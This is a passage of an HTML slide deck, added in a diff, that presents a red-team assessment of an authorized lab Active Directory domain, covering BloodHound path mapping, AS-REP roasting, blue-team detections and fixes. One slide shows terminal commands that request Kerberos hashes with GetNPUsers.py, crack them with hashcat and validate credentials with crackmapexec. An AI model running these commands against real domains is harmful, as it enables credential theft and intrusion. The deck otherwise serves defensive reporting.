+          <div class="card stat" style="padding:16px"><div class="num" style="font-size:34px">2</div><div class="lab">computers</div></div>
+          <div class="card stat" style="padding:16px"><div class="num c" style="font-size:34px">1s</div><div class="lab">to map all</div></div>
+        </div>
+      </div>
+      <div class="vcenter">
+        <div class="card good"><div class="ct good" style="color:var(--good)">Result — a good finding</div>
+          <div class="big">No path found</div>
+          <p>Pathfinding from <span class="mono">jdoe</span> → Domain Admins returned <b>no routes</b>. Least privilege is holding — no accidental <span class="mono">GenericAll</span>/<span class="mono">WriteDacl</span> to abuse.</p>
+          <p style="margin-top:12px; color:var(--muted)">So escalation must pivot to <b>credential theft</b> → next slide.</p>
+        </div>
+        <div style="margin-top:14px; display:flex; gap:8px; flex-wrap:wrap">
+          <span class="pill att">T1087.002</span><span class="pill att">T1069.002</span><span class="pill att">TA0007 Discovery</span>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 16. AS-REP ROASTING ============ -->
+  <section class="slide" data-title="AS-REP Roasting">
+    <span class="kicker" style="color:var(--violet)"><span></span>Wave Two · Technique 2</span>
+    <h2 class="headline">AS-REP Roasting — a password without logging in</h2>
+    <div class="content split">
+      <div class="vcenter">
+        <p class="lede" style="margin-bottom:16px">Accounts with <b>pre-authentication disabled</b> will hand out a hash to anyone who asks — no password needed. Take it offline, crack it against a wordlist. <b class="hl-r">No lockout, no admin, near-silent.</b></p>
+        <ul class="clean r">
+          <li>Only a <b>username</b> is needed to request the hash</li>
+          <li>Cracking happens <b>entirely offline</b> — zero network noise</li>
+          <li>Weak password + no pre-auth = a <b>critical backdoor</b></li>
+        </ul>
+        <div style="margin-top:10px"><span class="pill att">T1558.004 · AS-REP Roasting</span></div>
+      </div>
+      <div class="vcenter">
+        <div class="term">
+          <div class="bar"><i></i><i></i><i></i></div>
+          <div><span class="p">$</span> <span class="cmd">GetNPUsers.py corp.local/ -usersfile users.txt</span></div>
+          <div class="g">jdoe, admin_install → PREAUTH set ✓ (safe)</div>
+          <div class="r">asmith → $krb5asrep$23$asmith@CORP...</div>
+          <div style="margin-top:12px"><span class="p">$</span> <span class="cmd">hashcat -m 18200 asrep.hash rockyou.txt</span></div>
+          <div class="g">Cracked: asmith : <span class="w">Password123!</span></div>
+          <div style="margin-top:12px"><span class="p">$</span> <span class="cmd">crackmapexec smb .100 -u asmith -p ...</span></div>
+          <div class="g">[+] STATUS_SUCCESS — valid creds</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 17. WAVE TWO — DEFENSE ============ -->
+  <section class="slide" data-title="Wave Two defenses">
+    <span class="kicker good">Wave Two · Blue-team response</span>
+    <h2 class="headline">How the defenders catch and close it</h2>
+    <div class="content grid g2" style="align-content:center">
+      <div class="card"><div class="ct" style="color:var(--violet)">Detect BloodHound</div><p>There's no single alert — watch the <b>volume</b>. A normal user doesn't fire 500 LDAP queries in 30 seconds. Baseline, then alert on spikes. Restrict remote SAM calls to Admins.</p></div>
+      <div class="card"><div class="ct" style="color:var(--violet)">Detect AS-REP Roasting</div><p>Alert on <b>Event ID 4768</b> with Pre-Auth Type&nbsp;=&nbsp;0 and RC4 (0x17) from an unusual IP. Ready-made <b>Splunk</b> &amp; <b>Sentinel (KQL)</b> queries are in the report.</p></div>
+      <div class="card good"><div class="ct good" style="color:var(--good)">Prevent — one script</div><p>PowerShell to find every account with pre-auth disabled and re-enable it in bulk: <span class="mono">Set-ADAccountControl -DoesNotRequirePreAuth $False</span>.</p></div>
+      <div class="card good"><div class="ct good" style="color:var(--good)">Strategic — Admin Tiering</div><p>Stop a compromised workstation from ever reaching the DC: deny Domain Admins the right to log on to workstations. Breaks the stepping-stone.</p></div>
+    </div>
+  </section>
+
+  <!-- ============ 18. LESSONS ============ -->
+  <section class="slide" data-title="Lessons learned">
+    <span class="kicker">Lessons learned</span>
+    <h2 class="headline">Three things a textbook won't tell you</h2>
+    <div class="content grid g3" style="align-content:center">
+      <div class="card pad-l accent"><div class="stat"><div class="num c" style="font-size:40px">01</div></div><div class="big" style="margin-top:14px">Defaults ≠ secure</div><p>Windows ships with process auditing <b>OFF</b>. The attack ran blind three times. The fix is one free GPO.</p></div>
+      <div class="card pad-l accent"><div class="stat"><div class="num c" style="font-size:40px">02</div></div><div class="big" style="margin-top:14px">Firewalls cut both ways</div><p>Inbound was blocked — great. But <b>outbound was wide open</b>. You need egress filtering too.</p></div>
+      <div class="card pad-l accent"><div class="stat"><div class="num c" style="font-size:40px">03</div></div><div class="big" style="margin-top:14px">The Downloads folder is the front line</div><p>Most ransomware &amp; APT intrusions start with a user running a file from Downloads. AppLocker is free and stops it.</p></div>
+    </div>
+  </section>
+
+  <!-- ============ 19. CLOSING ============ -->
+  <section class="slide cover" data-title="Close" style="background:radial-gradient(900px 520px at 80% 15%, rgba(46,230,166,0.14), transparent 60%), linear-gradient(180deg,#0a1320,#070a11)">
+    <div class="brandrow"><div class="logo" style="background:linear-gradient(135deg,var(--good),var(--cyan))">✓</div><div class="who">Summary &amp; next steps</div></div>
+    <h1 style="font-size:58px">Small changes,<br>outsized protection.</h1>
+    <div class="strap">The engagement proved a fast, quiet compromise is possible <b>today</b> — and that the <b class="hl-g">four fixes</b> close it at near-zero cost. Wave Two shows the roadmap defenders should map before an attacker does.</div>
+    <div class="metarow">
+      <div class="m"><div class="k">Immediate</div><div class="v">Enable process auditing + SIEM</div></div>
+      <div class="m"><div class="k">This quarter</div><div class="v">AppLocker + egress filtering</div></div>
+      <div class="m"><div class="k">Next</div><div class="v">Run BloodHound on ourselves first</div></div>
+    </div>
+    <p style="margin-top:40px; color:var(--faint); font-size:15px">Kshitij Bhatt · Security Engineering Intern · 63 SATS — Cyber Security Force &nbsp;·&nbsp; Isolated lab, fully authorized.</p>
+  </section>
+
+  </div><!--/scaler-->
+</div><!--/stage-->
+
+<div id="footer">
+  <div class="ftitle" id="ftitle">Red Team Assessment</div>
+  <div></div>
+</div>
+<div id="nav">
+  <button id="prev" title="Previous (←)">‹</button>
+  <div class="fnum"><span id="cur">1</span> / <span id="tot">19</span></div>
+  <button id="next" title="Next (→)">›</button>
+</div>
+<div class="hint"><kbd>←</kbd> <kbd>→</kbd> navigate · <kbd>F</kbd> fullscreen · <kbd>P</kbd> print</div>
+
+<script>
+(function(){
+  const slides=[...document.querySelectorAll('.slide')];
+  const total=slides.length;
+  let i=0;
+  const cur=document.getElementById('cur'), tot=document.getElementById('tot'),
+        ft=document.getElementById('ftitle'), prog=document.getElementById('progress');
+  tot.textContent=total;
+
+  function show(n){
+    i=Math.max(0,Math.min(total-1,n));
+    slides.forEach((s,idx)=>s.classList.toggle('active',idx===i));
+    cur.textContent=i+1;
+    ft.textContent=slides[i].dataset.title||'';
+    prog.style.width=((i)/(total-1)*100)+'%';
+    history.replaceState(null,'','#'+(i+1));
+  }
+  function next(){show(i+1)} function prev(){show(i-1)}
+
+  document.getElementById('next').onclick=next;
+  document.getElementById('prev').onclick=prev;
+
+  document.addEventListener('keydown',e=>{
+    if(['ArrowRight','PageDown',' '].includes(e.key)){e.preventDefault();next();}
+    else if(['ArrowLeft','PageUp'].includes(e.key)){e.preventDefault();prev();}
+    else if(e.key==='Home'){show(0);} else if(e.key==='End'){show(total-1);}
+    else if(e.key==='f'||e.key==='F'){ if(!document.fullscreenElement)document.documentElement.requestFullscreen(); else document.exitFullscreen(); }
+    else if(e.key==='p'||e.key==='P'){ window.print(); }
+    else if(/^[0-9]$/.test(e.key)){ show(parseInt(e.key,10)-1); }
+  });
+
+  // touch swipe
+  let x0=null;
+  addEventListener('touchstart',e=>x0=e.touches[0].clientX,{passive:true});
+  addEventListener('touchend',e=>{ if(x0===null)return; const dx=e.changedTouches[0].clientX-x0; if(Math.abs(dx)>50){dx<0?next():prev();} x0=null;},{passive:true});
+
+  // fit-to-viewport scaling
+  const scaler=document.getElementById('scaler');
+  function fit(){
+    const pad=48;
+    const sx=(innerWidth-pad)/1280, sy=(innerHeight-pad)/720;
+    scaler.style.transform='scale('+Math.min(sx,sy,1.35)+')';
+  }
+  addEventListener('resize',fit); fit();
+
+  // deep-link
+  const start=parseInt((location.hash||'').replace('#',''),10);
+  show(Number.isFinite(start)&&start>=1?start-1:0);
+})();
+</script>
+</body>
+</html>
